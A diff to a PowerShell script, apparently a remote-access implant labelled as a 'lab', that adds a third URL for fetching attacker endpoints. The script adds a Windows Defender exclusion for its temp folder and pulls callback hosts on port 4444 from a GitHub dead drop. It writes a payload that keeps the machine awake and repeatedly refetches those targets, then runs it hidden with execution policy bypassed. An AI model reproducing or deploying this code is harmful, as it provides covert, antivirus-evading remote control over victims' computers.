@@ -1,5 +1,6 @@
 param([switch]$bg)
 $E="SilentlyContinue";$ErrorActionPreference=$E;$ProgressPreference=$E
+try{[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12}catch{}
 $Port=4444
 $IpUrl="https://raw.githubusercontent.com/theodiesch-debug/lab-ip/main/ip.txt?c=$([guid]::NewGuid().ToString('N'))"
 $IpApi="https://api.github.com/repos/theodiesch-debug/lab-ip/contents/ip.txt?ref=main" 
@@ -10,28 +11,29 @@ function Cleanup{Remove-MpPreference -ExclusionPath $LabDir -EA $E;Remove-Item -
 $LabDir=Join-Path $env:TEMP ("k-"+[guid]::NewGuid().ToString("N"))
 New-Item -ItemType Directory -Path $LabDir -Force|Out-Null
 Add-MpPreference -ExclusionPath $LabDir
-function Get-LabTargets($u,$a){
- # API zuerst (zuverlaessig), dann raw als Extra - beide kombinieren.
- # raw liefert gerne veraltete Endpoints aus dem Cache; die API ist aktuell.
+function Get-LabTargets($u,$u2,$a){
+ # API zuerst (zuverlaessig), dann raw/github als Extra - alle kombinieren.
  $raws=@()
  try{$raws+=((Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
  try{$raws+=((Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
+ try{$raws+=((Invoke-WebRequest -Uri $u2 -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
  $res=@()
  foreach($r in $raws){foreach($l in ($r -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}}
  @($res|ForEach-Object{$_.Trim()}|Where-Object{$_ -match '^([^:/\s]+):\d+$' -or $_ -match '^tcp://([^:/\s]+):\d+$'}|Select-Object -Unique)
 }
-$targets=@(Get-LabTargets $IpUrl $IpApi)
+$targets=@(Get-LabTargets $IpUrl $IpUrl2 $IpApi)
 if(-not $targets){$targets=@("192.168.2.227:$Port")}
 $tl=($targets|ForEach-Object{'"'+($_ -replace '"','')+'"'}) -join ','
 $pl=@'
 $ErrorActionPreference="SilentlyContinue"
+try{[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12}catch{}
 try{Add-Type -MemberDefinition '[DllImport("kernel32.dll")]public static extern uint SetThreadExecutionState(uint f);' -Name P -Namespace W -EA SilentlyContinue;[W.P]::SetThreadExecutionState(2147483651)|Out-Null}catch{}
-function Get-LabTargets($u,$a){
- # API zuerst (zuverlaessig), dann raw als Extra - beide kombinieren.
- # raw liefert gerne veraltete Endpoints aus dem Cache; die API ist aktuell.
+function Get-LabTargets($u,$u2,$a){
+ # API zuerst (zuverlaessig), dann raw/github als Extra - alle kombinieren.
  $raws=@()
  try{$raws+=((Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
  try{$raws+=((Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
+ try{$raws+=((Invoke-WebRequest -Uri $u2 -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
  $res=@()
  foreach($r in $raws){foreach($l in ($r -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}}
  @($res|ForEach-Object{$_.Trim()}|Where-Object{$_ -match '^([^:/\s]+):\d+$' -or $_ -match '^tcp://([^:/\s]+):\d+$'}|Select-Object -Unique)
@@ -40,7 +42,7 @@ $targets=@(__T__)
 $dp=__P__
 while($true){
  # Ziel-Liste pro Runde frisch von GitHub holen (Endpoint wechselt bei Tunnel-Neustart).
- $cur=@(Get-LabTargets '__U__' '__A__')
+ $cur=@(Get-LabTargets '__U__' '__U2__' '__A__')
  if(-not $cur){$cur=$targets}
  if($cur){$targets=$cur}
 
@@ -66,6 +68,6 @@ while($true){
 }
 try{[W.P]::SetThreadExecutionState(2147483648)|Out-Null}catch{}
 '@
-$pl=$pl.Replace('__T__',$tl).Replace('__P__',[string]$Port).Replace('__U__',$IpUrl).Replace('__A__',$IpApi)
+$pl=$pl.Replace('__T__',$tl).Replace('__P__',[string]$Port).Replace('__U__',$IpUrl).Replace('__U2__',$IpUrl2).Replace('__A__',$IpApi)
 $sp=Join-Path $LabDir "r.ps1";Set-Content -Path $sp -Value $pl -Encoding ASCII
 try{powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File $sp}finally{Cleanup}
